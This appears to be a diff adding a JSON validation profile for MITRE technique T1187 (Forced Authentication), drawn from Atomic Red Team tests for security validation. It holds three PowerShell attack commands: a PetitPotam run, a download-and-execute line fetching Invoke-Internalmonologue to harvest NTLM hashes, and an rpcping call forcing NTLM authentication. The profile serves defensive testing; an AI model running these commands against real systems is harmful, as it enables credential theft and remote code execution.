@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1187",
+  "name": "T1187: Forced Authentication",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1187.",
+  "technique_ids": [
+    "T1187"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1187",
+      "technique_name": "Forced Authentication",
+      "name": "PetitPotam",
+      "auto_generated_guid": "485ce873-2e65-4706-9c7e-ae3ab9e14213",
+      "executor": "powershell",
+      "command": "& \"#{petitpotam_path}\" #{captureServerIP} #{targetServerIP} #{efsApi}\nWrite-Host \"End of PetitPotam attack\"\n"
+    },
+    {
+      "technique_id": "T1187",
+      "technique_name": "Forced Authentication",
+      "name": "WinPwn - PowerSharpPack - Retrieving NTLM Hashes without Touching LSASS",
+      "auto_generated_guid": "7f06b25c-799e-40f1-89db-999c9cc84317",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Internalmonologue.ps1')\nInvoke-Internalmonologue -command \"-Downgrade true -impersonate true -restore true\""
+    },
+    {
+      "technique_id": "T1187",
+      "technique_name": "Forced Authentication",
+      "name": "Trigger an authenticated RPC call to a target server with no Sign flag set",
+      "auto_generated_guid": "81cfdd7f-1f41-4cc5-9845-bb5149438e37",
+      "executor": "powershell",
+      "command": "rpcping -s #{server_ip} -e #{custom_port} /a connect /u NTLM 1>$Null"
+    }
+  ]
+}
